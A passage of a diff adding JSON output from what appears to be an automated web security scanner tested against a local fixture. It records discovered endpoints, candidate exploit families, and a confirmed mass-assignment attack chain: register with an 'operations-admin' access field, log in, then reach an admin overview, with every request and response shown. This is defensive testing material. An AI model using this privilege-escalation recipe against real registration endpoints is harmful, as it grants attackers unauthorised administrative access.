+          "title": "Inspect the relevant response headers",
+          "method": "GET",
+          "path": "/workspace/operations/overview",
+          "headers": {},
+          "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+        }
+      ],
+      "evidence_grade": "NA",
+      "verification_state": "not_applicable_discovery",
+      "evidence_review_requirements": [],
+      "assertion_strengths": []
+    },
+    {
+      "type": "endpoint",
+      "value": "http://127.0.0.1:54647/workspace/operations/overview",
+      "source": "katana",
+      "response_context": {
+        "status": 401,
+        "media_type": "application/json",
+        "header_names": [
+          "content-length",
+          "content-type",
+          "date",
+          "server"
+        ],
+        "json_top_level_keys": [
+          "error"
+        ],
+        "products": [
+          {
+            "product": "WebChainMeter",
+            "version": "1",
+            "source": "http_response_header",
+            "header": "server"
+          }
+        ]
+      },
+      "severity": "info",
+      "detail": {
+        "method": "GET",
+        "discovered_from_source": true,
+        "surface_markers": []
+      },
+      "finding_id": "F-005",
+      "id": "F-005",
+      "primary_class": "authn",
+      "what_this_establishes": "An authentication-related boundary or input surface was observed.",
+      "what_this_does_not_establish": "It does not establish an authentication bypass or a valid session.",
+      "chain_roles": [
+        "candidate_surface"
+      ],
+      "candidate_families": [
+        "sqli_auth_bypass_to_idor",
+        "php_type_juggling_to_auth_bypass",
+        "nosql_injection_login"
+      ],
+      "candidate_exploits": [
+        {
+          "family": "sqli_auth_bypass_to_idor",
+          "tested": false,
+          "outcome": "not_attempted"
+        },
+        {
+          "family": "php_type_juggling_to_auth_bypass",
+          "tested": false,
+          "outcome": "not_attempted"
+        },
+        {
+          "family": "nosql_injection_login",
+          "tested": false,
+          "outcome": "not_attempted"
+        }
+      ],
+      "suggested_manual_tests": [
+        "Compare authorized and unauthenticated responses without changing the target state.",
+        "Review session creation, expiry, and error handling around the observed form or endpoint."
+      ],
+      "validation_steps": [
+        {
+          "title": "Replay the recorded observation",
+          "method": "GET",
+          "path": "/workspace/operations/overview",
+          "headers": {},
+          "expected": "The same GET route and response shape should be observable; this confirms reachability only."
+        },
+        {
+          "title": "Test the authentication boundary with a controlled invalid credential",
+          "method": "GET",
+          "path": "/workspace/operations/overview",
+          "headers": {},
+          "expected": "Verify rejection behavior (status/error shape) and rate limiting; a new session/token is required to claim an auth bypass."
+        }
+      ],
+      "evidence_grade": "NA",
+      "verification_state": "not_applicable_discovery",
+      "evidence_review_requirements": [],
+      "assertion_strengths": []
+    }
+  ],
+  "finding_first_proposals": [],
+  "hypotheses_proposed": [
+    {
+      "chain_type": "mass_assignment_to_admin",
+      "proposal": {
+        "schema_version": 1,
+        "kind": "family",
+        "claim": "Check whether the registration route /members/enroll, supported by recon or the selected operator profile, returns the requested privilege field. A registration response can establish an E1 observation; login and protected-route steps are included only when both routes are scanner-discovered or explicitly declared by the selected profile.",
+        "supporting_finding_ids": [
+          "F-002",
+          "F-003",
+          "F-005"
+        ],
+        "relationship": "See family reasoning; a relationship remains a hypothesis.",
+        "assumptions": [],
+        "missing_evidence": [],
+        "review_procedure": [
+          "Register at /members/enroll and check the exact returned privilege field",
+          "Log in with the newly registered account and require the profile's token field",
+          "Check authenticated access to /workspace/operations/overview against its unauthenticated response"
+        ],
+        "citation_status": "referenced_findings_unchecked",
+        "execution": "bounded_validation",
+        "outcome": "confirmed"
+      },
+      "findings_used": [
+        {
+          "type": "discovered_endpoint",
+          "value": "http://127.0.0.1:54647/members/enroll",
+          "source": "katana_html",
+          "discovery_context": {
+            "source_status": 200,
+            "source_media_type": "text/html",
+            "source_header_names": [
+              "content-length",
+              "content-type",
+              "date",
+              "server"
+            ]
+          },
+          "severity": "info",
+          "detail": {
+            "discovered_from": "http://127.0.0.1:54647",
+            "reference_kind": "form",
+            "method": "POST",
+            "input_names": [
+              "handle",
+              "passphrase",
+              "membership.access"
+            ],
+            "enctype": "",
+            "file_input_names": [],
+            "content_type": "",
+            "body_shape": "",
+            "body_fields": [],
+            "surface_markers": []
+          },
+          "finding_id": "F-002",
+          "id": "F-002",
+          "primary_class": "configuration",
+          "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+          "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+          "chain_roles": [
+            "candidate_surface"
+          ],
+          "candidate_families": [
+            "file_upload_to_rce",
+            "cors_misconfig_to_data_theft"
+          ],
+          "candidate_exploits": [
+            {
+              "family": "file_upload_to_rce",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "cors_misconfig_to_data_theft",
+              "tested": false,
+              "outcome": "not_attempted"
+            }
+          ],
+          "suggested_manual_tests": [
+            "Verify the observation on a repeat request and inspect the relevant response headers.",
+            "Compare the setting with the application's intended security policy."
+          ],
+          "validation_steps": [
+            {
+              "title": "Manual state-changing replay with authorized test data",
+              "method": "POST",
+              "path": "/members/enroll",
+              "headers": {
+                "Content-Type": "application/json"
+              },
+              "body": {
+                "handle": "<TEST_HANDLE>",
+                "passphrase": "<AUTHORIZED_TEST_VALUE>",
+                "membership.access": "<TEST_MEMBERSHIP.ACCESS>"
+              },
+              "expected": "The same POST route and response shape should be observable; this confirms reachability only."
+            },
+            {
+              "title": "Inspect the relevant response headers",
+              "method": "GET",
+              "path": "/members/enroll",
+              "headers": {},
+              "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+            }
+          ],
+          "evidence_grade": "NA",
+          "verification_state": "not_applicable_discovery",
+          "evidence_review_requirements": [],
+          "assertion_strengths": []
+        },
+        {
+          "type": "discovered_endpoint",
+          "value": "http://127.0.0.1:54647/identity/sessions",
+          "source": "katana_html",
+          "discovery_context": {
+            "source_status": 200,
+            "source_media_type": "text/html",
+            "source_header_names": [
+              "content-length",
+              "content-type",
+              "date",
+              "server"
+            ]
+          },
+          "severity": "info",
+          "detail": {
+            "discovered_from": "http://127.0.0.1:54647",
+            "reference_kind": "form",
+            "method": "POST",
+            "input_names": [
+              "handle",
+              "passphrase"
+            ],
+            "enctype": "",
+            "file_input_names": [],
+            "content_type": "",
+            "body_shape": "",
+            "body_fields": [],
+            "surface_markers": []
+          },
+          "finding_id": "F-003",
+          "id": "F-003",
+          "primary_class": "configuration",
+          "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+          "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+          "chain_roles": [
+            "candidate_surface"
+          ],
+          "candidate_families": [
+            "file_upload_to_rce",
+            "cors_misconfig_to_data_theft"
+          ],
+          "candidate_exploits": [
+            {
+              "family": "file_upload_to_rce",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "cors_misconfig_to_data_theft",
+              "tested": false,
+              "outcome": "not_attempted"
+            }
+          ],
+          "suggested_manual_tests": [
+            "Verify the observation on a repeat request and inspect the relevant response headers.",
+            "Compare the setting with the application's intended security policy."
+          ],
+          "validation_steps": [
+            {
+              "title": "Manual state-changing replay with authorized test data",
+              "method": "POST",
+              "path": "/identity/sessions",
+              "headers": {
+                "Content-Type": "application/json"
+              },
+              "body": {
+                "handle": "<TEST_HANDLE>",
+                "passphrase": "<AUTHORIZED_TEST_VALUE>"
+              },
+              "expected": "The same POST route and response shape should be observable; this confirms reachability only."
+            },
+            {
+              "title": "Inspect the relevant response headers",
+              "method": "GET",
+              "path": "/identity/sessions",
+              "headers": {},
+              "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+            }
+          ],
+          "evidence_grade": "NA",
+          "verification_state": "not_applicable_discovery",
+          "evidence_review_requirements": [],
+          "assertion_strengths": []
+        },
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:54647/workspace/operations/overview",
+          "source": "katana",
+          "response_context": {
+            "status": 401,
+            "media_type": "application/json",
+            "header_names": [
+              "content-length",
+              "content-type",
+              "date",
+              "server"
+            ],
+            "json_top_level_keys": [
+              "error"
+            ],
+            "products": [
+              {
+                "product": "WebChainMeter",
+                "version": "1",
+                "source": "http_response_header",
+                "header": "server"
+              }
+            ]
+          },
+          "severity": "info",
+          "detail": {
+            "method": "GET",
+            "discovered_from_source": true,
+            "surface_markers": []
+          },
+          "finding_id": "F-005",
+          "id": "F-005",
+          "primary_class": "authn",
+          "what_this_establishes": "An authentication-related boundary or input surface was observed.",
+          "what_this_does_not_establish": "It does not establish an authentication bypass or a valid session.",
+          "chain_roles": [
+            "candidate_surface"
+          ],
+          "candidate_families": [
+            "sqli_auth_bypass_to_idor",
+            "php_type_juggling_to_auth_bypass",
+            "nosql_injection_login"
+          ],
+          "candidate_exploits": [
+            {
+              "family": "sqli_auth_bypass_to_idor",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "php_type_juggling_to_auth_bypass",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "nosql_injection_login",
+              "tested": false,
+              "outcome": "not_attempted"
+            }
+          ],
+          "suggested_manual_tests": [
+            "Compare authorized and unauthenticated responses without changing the target state.",
+            "Review session creation, expiry, and error handling around the observed form or endpoint."
+          ],
+          "validation_steps": [
+            {
+              "title": "Replay the recorded observation",
+              "method": "GET",
+              "path": "/workspace/operations/overview",
+              "headers": {},
+              "expected": "The same GET route and response shape should be observable; this confirms reachability only."
+            },
+            {
+              "title": "Test the authentication boundary with a controlled invalid credential",
+              "method": "GET",
+              "path": "/workspace/operations/overview",
+              "headers": {},
+              "expected": "Verify rejection behavior (status/error shape) and rate limiting; a new session/token is required to claim an auth bypass."
+            }
+          ],
+          "evidence_grade": "NA",
+          "verification_state": "not_applicable_discovery",
+          "evidence_review_requirements": [],
+          "assertion_strengths": []
+        }
+      ],
+      "reasoning": "Check whether the registration route /members/enroll, supported by recon or the selected operator profile, returns the requested privilege field. A registration response can establish an E1 observation; login and protected-route steps are included only when both routes are scanner-discovered or explicitly declared by the selected profile.",
+      "steps": [
+        {
+          "method": "POST",
+          "path": "/members/enroll",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": {
+            "handle": "{{reg_username}}",
+            "passphrase": "{{reg_pass}}",
+            "membership.access": "operations-admin"
+          },
+          "expect": {
+            "status_in": [
+              200,
+              201
+            ],
+            "json_equals": {
+              "data.membership.workspace": "operations"
+            }
+          },
+          "note": "Register at /members/enroll and check the exact returned privilege field"
+        },
+        {
+          "method": "POST",
+          "path": "/identity/sessions",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": {
+            "handle": "{{reg_username}}",
+            "passphrase": "{{reg_pass}}"
+          },
+          "extract": {
+            "token": "session.credentials.token"
+          },
+          "expect": {
+            "status_in": [
+              200,
+              201
+            ],
+            "json_has": "session.credentials.token"
+          },
+          "note": "Log in with the newly registered account and require the profile's token field"
+        },
+        {
+          "method": "GET",
+          "path": "/workspace/operations/overview",
+          "headers": {
+            "Authorization": "Session {{token}}"
+          },
+          "body": null,
+          "expect": {
+            "status": 200,
+            "body_differs_from_unauthenticated": true
+          },
+          "confirm": {
+            "json_equals": {
+              "mode": "operations_admin",
+              "scope": "workspace:operations"
+            },
+            "body_differs_from_unauthenticated": true
+          },
+          "note": "Check authenticated access to /workspace/operations/overview against its unauthenticated response"
+        }
+      ],
+      "validated": true,
+      "status": "confirmed",
+      "outcome": "confirmed",
+      "validation_reason": "Explicit final-effect assertions passed",
+      "evidence": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:54647/members/enroll",
+          "status_code": 201,
+          "ok": true,
+          "reason": "status 201 in [200, 201]:True, json_equals 'data.membership.workspace':True",
+          "response_json_paths": [
+            "data",
+            "data.memberId",
+            "data.membership",
+            "data.membership.access",
+            "data.membership.workspace"
+          ],
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:48 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "91"
+          },
+          "body_preview": "{\"data\":{\"memberId\":1,\"membership\":{\"workspace\":\"operations\",\"access\":\"operations-admin\"}}}",
+          "discovered_references": [],
+          "flag_pattern": false,
+          "assertions": [
+            {
+              "name": "status_in",
+              "passed": true,
+              "strength": "weak"
+            },
+            {
+              "name": "json_equals",
+              "passed": true,
+              "strength": "strong"
+            }
+          ]
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:54647/identity/sessions",
+          "status_code": 200,
+          "ok": true,
+          "reason": "status 200 in [200, 201]:True, json_has 'session.credentials.token':True",
+          "response_json_paths": [
+            "session",
+            "session.credentials",
+            "session.credentials.token"
+          ],
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:49 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "72"
+          },
+          "body_preview": "{\"session\":{\"credentials\":{\"token\":\"[REDACTED]\"}}}",
+          "discovered_references": [],
+          "flag_pattern": false,
+          "assertions": [
+            {
+              "name": "status_in",
+              "passed": true,
+              "strength": "weak"
+            },
+            {
+              "name": "json_has",
+              "passed": true,
+              "strength": "medium"
+            }
+          ]
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:54647/workspace/operations/overview",
+          "status_code": 401,
+          "ok": true,
+          "reason": "unauthenticated same-resource baseline",
+          "baseline": true,
+          "independent_observation": true,
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:49 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "28"
+          },
+          "body_length": 28
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:54647/workspace/operations/overview",
+          "status_code": 200,
+          "ok": true,
+          "reason": "status 200==200:True, body_differs_from_unauthenticated:True",
+          "response_json_paths": [
+            "message",
+            "mode",
+            "scope"
+          ],
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:49 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "100"
+          },
+          "body_preview": "{\"mode\":\"operations_admin\",\"scope\":\"workspace:operations\",\"message\":\"Operations overview available\"}",
+          "discovered_references": [],
+          "flag_pattern": false,
+          "assertions": [
+            {
+              "name": "status",
+              "passed": true,
+              "strength": "weak"
+            },
+            {
+              "name": "body_differs_from_unauthenticated",
+              "passed": true,
+              "strength": "strong"
+            }
+          ],
+          "unauthenticated_baseline": {
+            "status_code": 401,
+            "body_length": 28
+          },
+          "confirmation_ok": true,
+          "confirmation_reason": "body_differs_from_unauthenticated:True, json_equals 'mode':True, json_equals 'scope':True",
+          "confirmation_assertions": [
+            {
+              "name": "json_equals",
+              "passed": true,
+              "strength": "strong"
+            },
+            {
+              "name": "body_differs_from_unauthenticated",
+              "passed": true,
+              "strength": "strong"
+            }
+          ]
+        }
+      ],
+      "oracle_evidence": [],
+      "confidence": 0.0,
+      "source": "deterministic_contract",
+      "extracted_context": {},
+      "principal_context": {},
+      "assertion_strengths": [
+        {
+          "name": "status_in",
+          "passed": true,
+          "strength": "weak",
+          "scope": "step",
+          "event_index": 1
+        },
+        {
+          "name": "json_equals",
+          "passed": true,
+          "strength": "strong",
+          "scope": "step",
+          "event_index": 1
+        },
+        {
+          "name": "status_in",
+          "passed": true,
+          "strength": "weak",
+          "scope": "step",
+          "event_index": 2
+        },
+        {
+          "name": "json_has",
+          "passed": true,
+          "strength": "medium",
+          "scope": "step",
+          "event_index": 2
+        },
+        {
+          "name": "status",
+          "passed": true,
+          "strength": "weak",
+          "scope": "step",
+          "event_index": 4
+        },
+        {
+          "name": "body_differs_from_unauthenticated",
+          "passed": true,
+          "strength": "strong",
+          "scope": "step",
+          "event_index": 4
+        },
+        {
+          "name": "json_equals",
+          "passed": true,
+          "strength": "strong",
+          "scope": "confirmation",
+          "event_index": 4
+        },
+        {
+          "name": "body_differs_from_unauthenticated",
+          "passed": true,
+          "strength": "strong",
+          "scope": "confirmation",
+          "event_index": 4
+        }
+      ],
+      "evidence_grade": "E2",
+      "verification_state": "verified",
+      "evidence_review_requirements": [],
+      "rag_context": {},
+      "human_review": {},
+      "validation_control": {
+        "status": "approved_automated",
+        "action": "auto_approve",
+        "reason_code": "in_scope_bounded_plan",
+        "reviewed_at": "2026-12-23T04:29:48.821581+00:00",
+        "steps": [
+          {
+            "hypothesis_id": "H-001",
+            "step_index": 1,
+            "action": "auto_approve",
+            "reason_code": "in_scope_bounded_step",
+            "reviewed_at": "2026-12-23T04:29:48.821808+00:00"
+          },
+          {
+            "hypothesis_id": "H-001",
+            "step_index": 2,
+            "action": "auto_approve",
+            "reason_code": "in_scope_bounded_step",
+            "reviewed_at": "2026-12-23T04:29:48.824882+00:00"
+          },
+          {
+            "hypothesis_id": "H-001",
+            "step_index": 3,
+            "action": "auto_approve",
+            "reason_code": "in_scope_bounded_step",
+            "reviewed_at": "2026-12-23T04:29:49.031620+00:00"
+          }
+        ],
+        "hypothesis_id": "H-001",
+        "approval_mode": "automated_scope_preflight"
+      },
+      "react_trace": [
+        {
+          "event": "deterministic_contract_match",
+          "contract_id": "mass-assignment-admin-v1",
+          "operation_evidence": [
+            {
+              "operation_id": "O-8eb6e118a3bf",
+              "route": "/members/enroll",
+              "method": "POST",
+              "source": "katana_html",
+              "request_fields": [
+                "handle",
+                "membership.access",
+                "passphrase"
+              ],
+              "response_fields": [],
+              "status": null,
+              "authentication_state": "unknown",
+              "operation_role": null,
+              "field_semantics": {}
+            },
+            {
+              "operation_id": "O-32b6eeba92d3",
+              "route": "/identity/sessions",
+              "method": "POST",
+              "source": "katana_html",
+              "request_fields": [
+                "handle",
+                "passphrase"
+              ],
+              "response_fields": [],
+              "status": null,
+              "authentication_state": "unknown",
+              "operation_role": null,
+              "field_semantics": {}
+            },
+            {
+              "operation_id": "O-7a94022dcc3a",
+              "route": "/workspace/operations/overview",
+              "method": "GET",
+              "source": "katana",
+              "request_fields": [],
+              "response_fields": [
+                "error"
+              ],
+              "status": 401,
+              "authentication_state": "denied",
+              "operation_role": null,
+              "field_semantics": {}
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "search_candidate_generation": {
+    "status": "skipped",
+    "candidate_count": 0,
+    "candidates": [],
+    "reason": "model-generated candidate recipes are advisory only in deterministic chain mode"
+  },
+  "chains_confirmed": [
+    {
+      "chain_type": "mass_assignment_to_admin",
+      "proposal": {
+        "schema_version": 1,
+        "kind": "family",
+        "claim": "Check whether the registration route /members/enroll, supported by recon or the selected operator profile, returns the requested privilege field. A registration response can establish an E1 observation; login and protected-route steps are included only when both routes are scanner-discovered or explicitly declared by the selected profile.",
+        "supporting_finding_ids": [
+          "F-002",
+          "F-003",
+          "F-005"
+        ],
+        "relationship": "See family reasoning; a relationship remains a hypothesis.",
+        "assumptions": [],
+        "missing_evidence": [],
+        "review_procedure": [
+          "Register at /members/enroll and check the exact returned privilege field",
+          "Log in with the newly registered account and require the profile's token field",
+          "Check authenticated access to /workspace/operations/overview against its unauthenticated response"
+        ],
+        "citation_status": "referenced_findings_unchecked",
+        "execution": "bounded_validation",
+        "outcome": "confirmed"
+      },
+      "findings_used": [
+        {
+          "type": "discovered_endpoint",
+          "value": "http://127.0.0.1:54647/members/enroll",
+          "source": "katana_html",
+          "discovery_context": {
+            "source_status": 200,
+            "source_media_type": "text/html",
+            "source_header_names": [
+              "content-length",
+              "content-type",
+              "date",
+              "server"
+            ]
+          },
+          "severity": "info",
+          "detail": {
+            "discovered_from": "http://127.0.0.1:54647",
+            "reference_kind": "form",
+            "method": "POST",
+            "input_names": [
+              "handle",
+              "passphrase",
+              "membership.access"
+            ],
+            "enctype": "",
+            "file_input_names": [],
+            "content_type": "",
+            "body_shape": "",
+            "body_fields": [],
+            "surface_markers": []
+          },
+          "finding_id": "F-002",
+          "id": "F-002",
+          "primary_class": "configuration",
+          "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+          "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+          "chain_roles": [
+            "candidate_surface"
+          ],
+          "candidate_families": [
+            "file_upload_to_rce",
+            "cors_misconfig_to_data_theft"
+          ],
+          "candidate_exploits": [
+            {
+              "family": "file_upload_to_rce",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "cors_misconfig_to_data_theft",
+              "tested": false,
+              "outcome": "not_attempted"
+            }
+          ],
+          "suggested_manual_tests": [
+            "Verify the observation on a repeat request and inspect the relevant response headers.",
+            "Compare the setting with the application's intended security policy."
+          ],
+          "validation_steps": [
+            {
+              "title": "Manual state-changing replay with authorized test data",
+              "method": "POST",
+              "path": "/members/enroll",
+              "headers": {
+                "Content-Type": "application/json"
+              },
+              "body": {
+                "handle": "<TEST_HANDLE>",
+                "passphrase": "<AUTHORIZED_TEST_VALUE>",
+                "membership.access": "<TEST_MEMBERSHIP.ACCESS>"
+              },
+              "expected": "The same POST route and response shape should be observable; this confirms reachability only."
+            },
+            {
+              "title": "Inspect the relevant response headers",
+              "method": "GET",
+              "path": "/members/enroll",
+              "headers": {},
+              "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+            }
+          ],
+          "evidence_grade": "NA",
+          "verification_state": "not_applicable_discovery",
+          "evidence_review_requirements": [],
+          "assertion_strengths": []
+        },
+        {
+          "type": "discovered_endpoint",
+          "value": "http://127.0.0.1:54647/identity/sessions",
+          "source": "katana_html",
+          "discovery_context": {
+            "source_status": 200,
+            "source_media_type": "text/html",
+            "source_header_names": [
+              "content-length",
+              "content-type",
+              "date",
+              "server"
+            ]
+          },
+          "severity": "info",
+          "detail": {
+            "discovered_from": "http://127.0.0.1:54647",
+            "reference_kind": "form",
+            "method": "POST",
+            "input_names": [
+              "handle",
+              "passphrase"
+            ],
+            "enctype": "",
+            "file_input_names": [],
+            "content_type": "",
+            "body_shape": "",
+            "body_fields": [],
+            "surface_markers": []
+          },
+          "finding_id": "F-003",
+          "id": "F-003",
+          "primary_class": "configuration",
+          "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+          "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+          "chain_roles": [
+            "candidate_surface"
+          ],
+          "candidate_families": [
+            "file_upload_to_rce",
+            "cors_misconfig_to_data_theft"
+          ],
+          "candidate_exploits": [
+            {
+              "family": "file_upload_to_rce",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "cors_misconfig_to_data_theft",
+              "tested": false,
+              "outcome": "not_attempted"
+            }
+          ],
+          "suggested_manual_tests": [
+            "Verify the observation on a repeat request and inspect the relevant response headers.",
+            "Compare the setting with the application's intended security policy."
+          ],
+          "validation_steps": [
+            {
+              "title": "Manual state-changing replay with authorized test data",
+              "method": "POST",
+              "path": "/identity/sessions",
+              "headers": {
+                "Content-Type": "application/json"
+              },
+              "body": {
+                "handle": "<TEST_HANDLE>",
+                "passphrase": "<AUTHORIZED_TEST_VALUE>"
+              },
+              "expected": "The same POST route and response shape should be observable; this confirms reachability only."
+            },
+            {
+              "title": "Inspect the relevant response headers",
+              "method": "GET",
+              "path": "/identity/sessions",
+              "headers": {},
+              "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+            }
+          ],
+          "evidence_grade": "NA",
+          "verification_state": "not_applicable_discovery",
+          "evidence_review_requirements": [],
+          "assertion_strengths": []
+        },
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:54647/workspace/operations/overview",
+          "source": "katana",
+          "response_context": {
+            "status": 401,
+            "media_type": "application/json",
+            "header_names": [
+              "content-length",
+              "content-type",
+              "date",
+              "server"
+            ],
+            "json_top_level_keys": [
+              "error"
+            ],
+            "products": [
+              {
+                "product": "WebChainMeter",
+                "version": "1",
+                "source": "http_response_header",
+                "header": "server"
+              }
+            ]
+          },
+          "severity": "info",
+          "detail": {
+            "method": "GET",
+            "discovered_from_source": true,
+            "surface_markers": []
+          },
+          "finding_id": "F-005",
+          "id": "F-005",
+          "primary_class": "authn",
+          "what_this_establishes": "An authentication-related boundary or input surface was observed.",
+          "what_this_does_not_establish": "It does not establish an authentication bypass or a valid session.",
+          "chain_roles": [
+            "candidate_surface"
+          ],
+          "candidate_families": [
+            "sqli_auth_bypass_to_idor",
+            "php_type_juggling_to_auth_bypass",
+            "nosql_injection_login"
+          ],
+          "candidate_exploits": [
+            {
+              "family": "sqli_auth_bypass_to_idor",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "php_type_juggling_to_auth_bypass",
+              "tested": false,
+              "outcome": "not_attempted"
+            },
+            {
+              "family": "nosql_injection_login",
+              "tested": false,
+              "outcome": "not_attempted"
+            }
+          ],
+          "suggested_manual_tests": [
+            "Compare authorized and unauthenticated responses without changing the target state.",
+            "Review session creation, expiry, and error handling around the observed form or endpoint."
+          ],
+          "validation_steps": [
+            {
+              "title": "Replay the recorded observation",
+              "method": "GET",
+              "path": "/workspace/operations/overview",
+              "headers": {},
+              "expected": "The same GET route and response shape should be observable; this confirms reachability only."
+            },
+            {
+              "title": "Test the authentication boundary with a controlled invalid credential",
+              "method": "GET",
+              "path": "/workspace/operations/overview",
+              "headers": {},
+              "expected": "Verify rejection behavior (status/error shape) and rate limiting; a new session/token is required to claim an auth bypass."
+            }
+          ],
+          "evidence_grade": "NA",
+          "verification_state": "not_applicable_discovery",
+          "evidence_review_requirements": [],
+          "assertion_strengths": []
+        }
+      ],
+      "reasoning": "Check whether the registration route /members/enroll, supported by recon or the selected operator profile, returns the requested privilege field. A registration response can establish an E1 observation; login and protected-route steps are included only when both routes are scanner-discovered or explicitly declared by the selected profile.",
+      "steps": [
+        {
+          "method": "POST",
+          "path": "/members/enroll",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": {
+            "handle": "{{reg_username}}",
+            "passphrase": "{{reg_pass}}",
+            "membership.access": "operations-admin"
+          },
+          "expect": {
+            "status_in": [
+              200,
+              201
+            ],
+            "json_equals": {
+              "data.membership.workspace": "operations"
+            }
+          },
+          "note": "Register at /members/enroll and check the exact returned privilege field"
+        },
+        {
+          "method": "POST",
+          "path": "/identity/sessions",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": {
+            "handle": "{{reg_username}}",
+            "passphrase": "{{reg_pass}}"
+          },
+          "extract": {
+            "token": "session.credentials.token"
+          },
+          "expect": {
+            "status_in": [
+              200,
+              201
+            ],
+            "json_has": "session.credentials.token"
+          },
+          "note": "Log in with the newly registered account and require the profile's token field"
+        },
+        {
+          "method": "GET",
+          "path": "/workspace/operations/overview",
+          "headers": {
+            "Authorization": "Session {{token}}"
+          },
+          "body": null,
+          "expect": {
+            "status": 200,
+            "body_differs_from_unauthenticated": true
+          },
+          "confirm": {
+            "json_equals": {
+              "mode": "operations_admin",
+              "scope": "workspace:operations"
+            },
+            "body_differs_from_unauthenticated": true
+          },
+          "note": "Check authenticated access to /workspace/operations/overview against its unauthenticated response"
+        }
+      ],
+      "validated": true,
+      "status": "confirmed",
+      "outcome": "confirmed",
+      "validation_reason": "Explicit final-effect assertions passed",
+      "evidence": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:54647/members/enroll",
+          "status_code": 201,
+          "ok": true,
+          "reason": "status 201 in [200, 201]:True, json_equals 'data.membership.workspace':True",
+          "response_json_paths": [
+            "data",
+            "data.memberId",
+            "data.membership",
+            "data.membership.access",
+            "data.membership.workspace"
+          ],
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:48 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "91"
+          },
+          "body_preview": "{\"data\":{\"memberId\":1,\"membership\":{\"workspace\":\"operations\",\"access\":\"operations-admin\"}}}",
+          "discovered_references": [],
+          "flag_pattern": false,
+          "assertions": [
+            {
+              "name": "status_in",
+              "passed": true,
+              "strength": "weak"
+            },
+            {
+              "name": "json_equals",
+              "passed": true,
+              "strength": "strong"
+            }
+          ]
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:54647/identity/sessions",
+          "status_code": 200,
+          "ok": true,
+          "reason": "status 200 in [200, 201]:True, json_has 'session.credentials.token':True",
+          "response_json_paths": [
+            "session",
+            "session.credentials",
+            "session.credentials.token"
+          ],
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:49 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "72"
+          },
+          "body_preview": "{\"session\":{\"credentials\":{\"token\":\"[REDACTED]\"}}}",
+          "discovered_references": [],
+          "flag_pattern": false,
+          "assertions": [
+            {
+              "name": "status_in",
+              "passed": true,
+              "strength": "weak"
+            },
+            {
+              "name": "json_has",
+              "passed": true,
+              "strength": "medium"
+            }
+          ]
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:54647/workspace/operations/overview",
+          "status_code": 401,
+          "ok": true,
+          "reason": "unauthenticated same-resource baseline",
+          "baseline": true,
+          "independent_observation": true,
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:49 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "28"
+          },
+          "body_length": 28
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:54647/workspace/operations/overview",
+          "status_code": 200,
+          "ok": true,
+          "reason": "status 200==200:True, body_differs_from_unauthenticated:True",
+          "response_json_paths": [
+            "message",
+            "mode",
+            "scope"
+          ],
+          "headers": {
+            "Server": "Phase12MembershipAccessFixture/1.0 Python/3.14.3",
+            "Date": "Wed, 23 Dec 2026 04:29:49 GMT",
+            "Content-Type": "application/json",
+            "Content-Length": "100"
+          },
